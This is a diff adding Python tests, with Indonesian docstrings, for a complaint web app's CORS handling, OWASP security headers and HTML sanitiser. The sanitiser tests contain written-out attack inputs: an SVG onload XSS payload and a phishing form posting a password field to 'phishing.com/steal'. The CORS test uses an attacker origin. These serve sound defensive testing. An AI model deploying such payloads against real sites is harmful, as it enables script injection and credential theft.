@@ -226,3 +226,75 @@ def test_chat_schema_auto_sanitization():
     assert "<iframe" not in req.message
     assert "Bagaimana cara lapor ke PPKS?" in req.message
     assert "Mohon infonya" in req.message
+
+
+def test_cors_preflight_options_for_whitelisted_origin(client):
+    """
+    Menguji bahwa permintaan preflight CORS OPTIONS dari domain sah menghasilkan HTTP 200
+    dan memuat allow-methods serta allow-origin yang valid.
+    """
+    response = client.options(
+        "/api/complaints",
+        headers={
+            "Origin": "http://localhost:5173",
+            "Access-Control-Request-Method": "POST",
+            "Access-Control-Request-Headers": "content-type",
+        },
+    )
+    assert response.status_code == 200
+    assert response.headers.get("access-control-allow-origin") == "http://localhost:5173"
+    assert "POST" in response.headers.get("access-control-allow-methods", "")
+
+
+def test_cors_preflight_options_rejects_unauthorized_origin(client):
+    """
+    Menguji bahwa permintaan preflight CORS OPTIONS dari domain jahat ditolak oleh server (HTTP 400).
+    """
+    response = client.options(
+        "/api/complaints",
+        headers={
+            "Origin": "http://evil-attacker.com",
+            "Access-Control-Request-Method": "POST",
+        },
+    )
+    assert response.status_code == 400
+    assert response.headers.get("access-control-allow-origin") is None
+
+
+def test_owasp_security_headers_present_on_error_responses(client):
+    """
+    Menguji bahwa SecurityHeadersMiddleware tetap menginjeksi header keamanan OWASP
+    bahkan pada HTTP error responses (404 Not Found & 422 Unprocessable Entity).
+    """
+    # 1. Kasus 404 Not Found
+    r404 = client.get("/api/nonexistent-endpoint-test")
+    assert r404.status_code == 404
+    assert r404.headers.get("x-content-type-options") == "nosniff"
+    assert r404.headers.get("x-frame-options") == "DENY"
+
+    # 2. Kasus 422 Unprocessable Entity
+    r422 = client.post("/api/complaints", json={})
+    assert r422.status_code == 422
+    assert r422.headers.get("x-content-type-options") == "nosniff"
+    assert r422.headers.get("x-frame-options") == "DENY"
+
+
+def test_sanitize_html_xss_svg_and_form():
+    """
+    Menguji netralisasi vektor serangan canggih berbasis SVG onload, form phishing, dan input injection.
+    """
+    # 1. SVG onload
+    svg_payload = "Fasilitas AC rusak <svg/onload=alert('svg_xss')> mohon dibenarkan"
+    cleaned_svg = sanitize_html_xss(svg_payload)
+    assert "<svg" not in cleaned_svg
+    assert "alert('svg_xss')" not in cleaned_svg
+    assert "Fasilitas AC rusak  mohon dibenarkan" == cleaned_svg
+
+    # 2. Form phishing injection
+    form_payload = "Klik disini <form action='http://phishing.com/steal'><input type='password'></form>"
+    cleaned_form = sanitize_html_xss(form_payload)
+    assert "<form" not in cleaned_form
+    assert "<input" not in cleaned_form
+    assert "phishing.com" not in cleaned_form
+    assert "Klik disini " == cleaned_form
+
